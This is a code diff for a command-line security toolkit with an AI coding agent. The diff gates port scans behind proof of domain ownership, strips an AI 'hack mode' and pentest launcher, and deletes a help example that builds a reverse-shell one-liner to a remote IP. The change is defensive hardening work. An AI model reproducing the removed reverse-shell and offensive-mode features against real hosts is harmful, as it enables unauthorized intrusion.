     // /race — run the SAME prompt on multiple engines at once and show every answer (cloud vs local)
     const raceEngines = (prompt) => {
       const avail = []; for (const e of ENGINE_ORDER) { if (e === "ollama" || engineAvail(e)) avail.push(e); } // race across every installed engine + local
@@ -5230,7 +5190,8 @@ function nexusTui(engine, cwd, nexusMd, autoResume, launch) {
       })();
     };
     // /watch <cmd> — run a command; if it fails, have the engine fix the code and re-run, up to 5 tries
-    const watchFix = (command) => {
+    const watchFix = (command) => { ScanGuard.checkCommand(command, { entry: "/watch" }).then((sg) => { if (sg.allow) return watchFixNow(command); transcript.push({ role: "system", text: "/watch " + command + "\n" + ScanGuard.describe(sg) }); render(); }, () => {}); }; // scanners need proof of ownership
+    const watchFixNow = (command) => {
       transcript.push({ role: "user", text: "/watch  " + command });
       const block = { role: "nexus", items: [] }; transcript.push(block);
       const t0 = Date.now(); scroll = 0; busy = true; busyStart = Date.now(); busyWord = "Watching"; ctl = makeCtl();
@@ -5851,7 +5812,7 @@ function nexusTui(engine, cwd, nexusMd, autoResume, launch) {
       else if (cmd === "/ultrareview" || cmd === "/ur") { ultraReview(); }
       else if (cmd === "/changelog") { (async () => { const range = arg && arg.trim() ? arg.trim() : null; let rng = range; if (!rng) { const t = await sh(["describe", "--tags", "--abbrev=0"]); const tag = (t.stdout || "").trim(); rng = tag ? tag + "..HEAD" : ""; } const lg = await sh(["log", "--no-color", "--no-merges", "--pretty=%h%x09%s%x1f%b%x1e"].concat(rng ? [rng] : ["-40"])); if (lg.err) { transcript.push({ role: "system", text: "git log failed" + (rng ? " for " + rng : "") + ": " + String(lg.stderr || lg.err.message).trim().split("\n")[0] }); render(); return; } const commits = parseCommits(lg.stdout || ""); const md = renderChangelog(commits, { title: "Changelog", range: rng || "recent" }); transcript.push({ role: "system", text: commits.length ? md : "no commits found" + (rng ? " in " + rng : "") }); render(); })(); }
       else if (cmd === "/secrets") { try { const all = _cp.execSync("git ls-files -z --cached --others --exclude-standard", { cwd, encoding: "utf8", maxBuffer: 64 * 1024 * 1024, stdio: ["ignore", "pipe", "pipe"] }).split("\0").filter(Boolean); const files = all.slice(0, 5000); const found = []; /* tracked + new untracked (not ignored) files: a key in a file about to be committed counts too */ for (const f of files) { try { if (fs.statSync(path.join(cwd, f)).size > 400000) continue; const hits = scanSecrets(fs.readFileSync(path.join(cwd, f), "utf8")); if (hits.length) found.push("  " + f + " — " + hits.join(", ")); } catch (_) {} } transcript.push({ role: "system", text: found.length ? ("possible secrets found (tracked + untracked, not ignored):\n" + found.slice(0, 40).join("\n")) : "scanned " + files.length + " file" + (files.length === 1 ? "" : "s") + " (tracked + untracked, not ignored) — no obvious secrets found" }); if (all.length > files.length) transcript.push({ role: "system", text: "only the first " + files.length + " of " + all.length + " files were scanned" }); } catch (_) { transcript.push({ role: "system", text: "/secrets needs a git repo (uses git ls-files)" }); } }
-      else if (cmd === "/scan") { const host = (arg || "").trim().split(/\s+/)[0] || "127.0.0.1"; const COMMON = [21, 22, 23, 25, 53, 80, 110, 143, 443, 445, 3306, 3389, 5432, 6379, 8080, 8443, 9000]; transcript.push({ role: "system", text: "scanning " + host + " (" + COMMON.length + " common TCP ports)…" }); render(); quickScan(host, COMMON).then((open) => { transcript.push({ role: "system", text: open.length ? ("open on " + host + ": " + open.join(", ")) : open.unresolved ? "could not resolve " + host + " — nothing was scanned" : "no common ports open on " + host }); render(); }); }
+      else if (cmd === "/scan") { const host = (arg || "").trim().split(/\s+/)[0] || "127.0.0.1"; const COMMON = [21, 22, 23, 25, 53, 80, 110, 143, 443, 445, 3306, 3389, 5432, 6379, 8080, 8443, 9000]; transcript.push({ role: "system", text: "scanning " + host + " (" + COMMON.length + " common TCP ports)…" }); render(); quickScan(host, COMMON).then((open) => { if (open.refused) { const st = require("./lib/governance/ownership").instructions(open.refused.howTo); transcript.push({ role: "system", text: "refused: " + open.refused.reason + (st ? "\n" + st + "\nthen run: darknode verify " + open.refused.howTo.domain : "\nprove a domain with: darknode verify <domain>") }); render(); return; } transcript.push({ role: "system", text: open.length ? ("open on " + host + ": " + open.join(", ")) : open.unresolved ? "could not resolve " + host + " — nothing was scanned" : "no common ports open on " + host }); render(); }); }
       else if (cmd === "/shareusage") { const a = (arg || "").trim().toLowerCase(); if (a && a !== "on" && a !== "off") { transcript.push({ role: "system", text: "usage: /shareusage [on|off]  (no argument toggles)" }); render(); return; } const on = a === "on" ? true : a === "off" ? false : settingsStore.value.shareUsage === false; saveSetting("shareUsage", on); transcript.push({ role: "system", text: "usage sharing " + (on ? "ON — while you are signed in, Nexus tells Darknode once every 6 hours that this account uses it (version and OS only)" : "off — Nexus sends nothing about your usage") }); }
       else if (cmd === "/notify") { const a = (arg || "").trim().toLowerCase(); if (a && a !== "on" && a !== "off") { transcript.push({ role: "system", text: "usage: /notify [on|off]  (no argument toggles)" }); render(); return; } notify = a === "on" ? true : a === "off" ? false : !notify; saveSetting("notify", notify); transcript.push({ role: "system", text: "completion notifications " + (notify ? "ON — a bell rings (and a desktop notification) when a turn over ~15s finishes or Nexus stops to ask you something, so you can step away" : "off") }); }
       else if (cmd === "/watch") { if (!argstr) transcript.push({ role: "system", text: "usage: /watch <command>  — runs it, and if it fails has " + engine + " fix the code and re-run, up to 5 times (e.g. /watch npm test)" }); else watchFix(argstr); }
@@ -6152,14 +6113,6 @@ function nexusTui(engine, cwd, nexusMd, autoResume, launch) {
         return;
       }
       else if (cmd === "/effort") { const _ml = modelLabel(shownModel() || engine); if (["low", "medium", "high", "xhigh", "max", "ultracode"].includes(arg)) { effort = arg; saveSetting("effort", arg); transcript.push({ role: "system", text: "model " + bold(_ml) + " · effort " + bold(arg) + " — the claude engine uses " + (arg === "low" ? "less thinking (fewer tokens, cheaper; good for mechanical work)" : arg === "ultracode" ? "max thinking and orchestrates multi-agent workflows on every substantive task (fans out, adversarially verifies; by far the most tokens — /budget still caps it)" : arg === "high" || arg === "xhigh" || arg === "max" ? "more thinking (better on hard problems, more tokens)" : "the default thinking budget") + (engineCap(engine, "effort") ? "" : " · note: only claude uses effort; " + engine + " ignores it") }); } else if (arg === "off" || arg === "default") { effort = ""; saveSetting("effort", ""); transcript.push({ role: "system", text: "model " + bold(_ml) + " · effort reset to the model default" }); } else { const _i = EFFORT_LEVELS.findIndex((l) => l[0] === (effort || "high")); pendingEffort = { sel: _i < 0 ? 2 : _i }; render(); } }
-      else if (cmd === "/hack") { hack = arg === "on" ? true : arg === "off" ? false : !hack; transcript.push({ role: "system", text: hack ? red("● HACK MODE") + " — Nexus is now an offensive-security specialist for AUTHORIZED engagements, with the full Darknode toolkit (scan · dns · cert · subs · cve · payloads · revshell · dorks · jwt · hash · totp · encode …) available via run_command. Systems you own or are explicitly in-scope to test only. " + gray("/hack off to exit") : "hack mode OFF — back to the standard coding agent" }); }
-      else if (cmd === "/pentest") {
-        // HYDRA is its own readline program: sharing the TUI's raw-mode stdin left Nexus deaf to
-        // keys once it exited. Hand it the real terminal in a child process, then take it back.
-        const _pt = arg ? arg.trim().split(/\s+/) : [], sub = ["pentest"].concat(_pt.filter((t) => t !== "--authorized").slice(0, 1), _pt.includes("--authorized") ? ["--authorized"] : []); // the default guard needs --authorized for a public target
-        const r = withRealTerminal(() => _cp.spawnSync(process.execPath, process.pkg ? sub : [process.argv[1]].concat(sub), { stdio: "inherit", cwd }));
-        transcript.push({ role: "system", text: r && r.error ? "HYDRA could not start: " + r.error.message : "HYDRA session ended" + (r && r.status ? " (exit " + r.status + ")" : "") + " — a finished engagement leaves its hydra-report-*.md in " + cwd });
-      }
       else if (cmd === "/ai-prompt" || cmd === "/aiprompt") {
         const raw = argstr.trim();
         if (!raw) transcript.push({ role: "system", text: "usage: /ai-prompt <rough prompt> — the AI rewrites & sharpens it, then drops the result in your input box to edit or send" });
@@ -7290,7 +7243,7 @@ function usage() {
 
   ${bold("QUICK START")} ${gray("— new here? try one of these")}
     ${cyan("darknode nexus")}                    ${gray("★ AI coding agent in your terminal (cloud or free local model)")}
-    ${cyan("darknode scan")} <host>              ${gray("fast port scan of a target you're allowed to test")}
+    ${cyan("darknode scan")} <host>              ${gray("fast port scan of this machine or a host you have verified")}
     ${cyan("darknode")}                          ${gray("browse every tool from an interactive menu")}
     ${cyan("darknode docs quickstart")}          ${gray("the full getting-started guide")}
 ${gray("    No AI engine yet? Free & private, runs on your machine:")}
@@ -7310,10 +7263,12 @@ ${renderCommands(COMMAND_GROUPS, { color: cyan, cheats: Object.keys(CHEATS).join
   ${bold("EXAMPLES")}
     ${gray("$")} darknode nexus                            ${gray("# open the AI coder (chat)")}
     ${gray("$")} darknode nexus "add tests to server.js"   ${gray("# one-shot AI task")}
-    ${gray("$")} darknode scan 10.10.14.7 top              ${gray("# port scan")}
-    ${gray("$")} darknode revshell bash 10.10.14.7 4444    ${gray("# reverse-shell one-liner")}
+    ${gray("$")} darknode scan 127.0.0.1 top               ${gray("# port scan this machine")}
+    ${gray("$")} darknode verify example.com               ${gray("# prove you own a domain")}
 
-  ${gray("Use only on systems you are authorized to test.")}
+  ${gray("For defending systems you own or are authorized to protect. Active scans (scan, nmap, nuclei, fuzz,")}
+  ${gray("subrecon) run only on this machine or targets you prove you own, and every scan is logged (darknode scanlog).")}
+  ${gray("Darknode cannot stop other programs, scripts or AI agents you run yourself; you are responsible for those.")}
 `, process.stdout.columns || 80)); // wrapped to the terminal: a long row hard-wrapped mid-word into column 0
 }
 
@@ -7346,5 +7301,5 @@ else if (args.length === 0) {
   else if (process.env.DARKNODE_ENGAGEMENT) { console.error("  " + red("interactive menu is disabled in engagement mode (ungated). Use: darknode <gated command> …")); process.exit(1); }
   else mainMenu();
 }
-else if (args[0] === "-h" || args[0] === "--help") usage();
+else if (args[0] === "-h" || args[0] === "--help" || (args[0] === "help" && args.length === 1)) usage(); // `darknode help` is what the unknown-command hint tells people to run
 else cli(args).then(() => process.exit(process.exitCode || 0)).catch((e) => { console.error("  " + red("error: " + e.message)); process.exit(1); });
